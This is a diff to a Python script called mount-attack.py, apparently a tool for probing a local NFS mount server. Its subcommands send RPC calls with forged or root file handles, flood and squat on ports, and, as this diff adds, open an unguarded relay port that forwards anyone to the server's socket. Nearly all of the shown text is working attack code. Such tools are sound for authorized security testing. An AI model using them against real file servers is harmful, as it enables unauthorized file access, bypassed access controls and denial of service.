@@ -7,12 +7,15 @@ usage: mount-attack.py calls ADDRESS PATH UID HANDLE   calls for the mounted PAT
                                                        HANDLE, the root's in hex, and with invented ones. A line for each
        mount-attack.py handle ADDRESS PATH UID         the root's handle in hex, from a server that gives it to the user UID
        mount-attack.py crowd PORT SECONDS              as many connections as it gets, always new ones
+       mount-attack.py relay SOCKET SECONDS            a port, which it prints, that leads anybody to SOCKET: a door without a
+                                                      guard, at which the calls have to succeed
        mount-attack.py squat PORT SECONDS              tries to listen at PORT until it can, and says who connects then
 ADDRESS is a port of this Mac or the path of a socket."""
 import os
 import socket
 import struct
 import sys
+import threading
 import time
 
 NFS, MOUNT = 100003, 100005
@@ -113,6 +116,41 @@ def crowd(port, seconds):
     print("made %d" % made)
 
 
+def carry(source, target):
+    try:
+        while data := source.recv(65536):
+            target.sendall(data)
+    except OSError:
+        pass
+    # whichever way ends first ends both
+    for s in (source, target):
+        try:
+            s.shutdown(socket.SHUT_RDWR)
+        except OSError:
+            pass
+
+
+def relay(path, seconds):
+    end = time.monotonic() + float(seconds)
+    listener = socket.create_server((LOCAL, 0))
+    print("port %d" % listener.getsockname()[1], flush=True)
+    while (left := end - time.monotonic()) > 0:
+        listener.settimeout(left)
+        try:
+            client, _ = listener.accept()
+        except socket.timeout:
+            return
+        client.settimeout(None)
+        try:
+            server = connect(path)
+        except OSError:
+            client.close()
+            continue
+        server.settimeout(None)
+        for ends in ((client, server), (server, client)):
+            threading.Thread(target=carry, args=ends, daemon=True).start()
+
+
 def squat(port, seconds):
     end, tried = time.monotonic() + float(seconds), 0
     print("begins", flush=True)
@@ -142,4 +180,4 @@ def squat(port, seconds):
 
 
 if __name__ == "__main__":
-    {"calls": calls, "handle": handle, "crowd": crowd, "squat": squat}[sys.argv[1]](*sys.argv[2:])
+    {"calls": calls, "handle": handle, "crowd": crowd, "relay": relay, "squat": squat}[sys.argv[1]](*sys.argv[2:])
